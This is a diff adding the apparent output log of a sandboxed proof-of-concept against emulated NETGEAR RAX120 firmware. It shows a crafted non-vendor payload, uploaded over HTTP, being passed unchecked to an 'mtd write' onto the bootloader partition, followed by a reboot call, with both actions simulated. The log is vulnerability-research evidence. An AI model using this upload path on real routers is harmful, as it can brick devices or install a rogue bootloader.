@@ -1,0 +1,44 @@
+payload.bin      : 65536 bytes  sha256=fcfd6a76b366a81190e3416cac16478f604ca2eee7a539f7824ed2c01d9b918c
+payload head     : b'B10-20 PoC: this is NOT a NETGEAR bootloader image (no header, no checksum)\ndevice:NOT-A-RAX120\n'
+payload sum&0xff : 0x07 (vendor images use 0xFF), 'device:RAX120' present: False
+request.body     : 65708 bytes (multipart/form-data; boundary=----B10-20PoCBoundary)
+bwrap exit status: 0
+---- commands the firmware ran through the stand-ins (xh_exec.log)
+xh: sh -c "[ ! -f /tmp/lang_file ] && nanddump /dev/mtd12
+xh: sh: "nanddump" finished with exit status 127
+xh: fake datalib: SET  'manageby_gui' = '1'
+xh: sh -c "cp /sbin/reboot /tmp/"
+xh: sh -c "/sbin/mtd write /tmp/uboot-upgrade.bin /dev/mtd/0 > /dev/null"
+xh: applet mtd: argv:
+xh: applet mtd:   argv[0] = /sbin/mtd
+xh: applet mtd:   argv[1] = write
+xh: applet mtd:   argv[2] = /tmp/uboot-upgrade.bin
+xh: applet mtd:   argv[3] = /dev/mtd/0
+xh: applet mtd: mtd write /tmp/uboot-upgrade.bin /dev/mtd/0 -> data would now be erased/written to /dev/mtd/0 (SIMULATED; copy kept as out/mtd0.written.bin)
+xh: fake datalib: SET  'GUI_Region' = 'English'
+xh: fake datalib: SET  'Language_Selection' = 'English'
+xh: sh -c "/sbin/reboot > /dev/console"
+xh: applet reboot: /sbin/reboot invoked by the firmware - reboot NOT executed
+---- HTTP response (http_response.txt, 4582 bytes)
+HTTP/1.0 200 OK
+Server: uhttpd/1.0.0
+Date: Tue, 29 Dec 2026 04:09:59 GMT
+X-Frame-Options: SAMEORIGIN
+Cache-Control: no-cache,no-store
+Pragma: no-cache
+Expires: 0
+X-Frame-Options: SAMEORIGIN
+Content-Type: text/html; charset="UTF-8"
+Connection: keep-alive
+
+<html>
+<head>
+<style type="text/css">
+html, body{ margin: 0; bor
+---- data the firmware handed to 'mtd write ... /dev/mtd/0' (out/mtd0.written.bin)
+size=65536 bytes
+fcfd6a76b366a81190e3416cac16478f604ca2eee7a539f7824ed2c01d9b918c  /home/tangzhiz
+B10-20 PoC: this is NOT a NETGEAR bootloader image (no header, no checksum)
+device:NOT-A-RAX120
+..............
+(byte-identical to the attacker payload payload.bin)
